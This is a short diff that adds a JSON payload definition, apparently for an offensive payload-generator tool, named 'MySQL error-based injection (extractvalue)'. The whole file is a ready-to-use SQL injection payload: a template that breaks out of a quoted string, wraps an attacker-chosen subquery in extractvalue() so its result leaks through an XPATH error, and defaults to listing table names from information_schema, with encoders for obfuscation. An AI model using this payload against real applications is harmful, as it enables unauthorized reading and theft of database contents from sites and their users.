@@ -1,0 +1,31 @@
+{
+  "id": "sqli.mysql.error",
+  "category": "sqli",
+  "name": "MySQL error-based injection (extractvalue)",
+  "description": "extractvalue() leaks data via XPATH error. MySQL.",
+  "fields": [
+    {
+      "name": "query",
+      "type": "textarea",
+      "label": "Subquery",
+      "default": "SELECT group_concat(table_name) FROM information_schema.tables",
+      "description": "Injected subquery/expression"
+    }
+  ],
+  "template": "' AND extractvalue(1,concat(0x7e,({{query}}),0x7e))-- -",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor"
+  ],
+  "escapeContext": "none",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
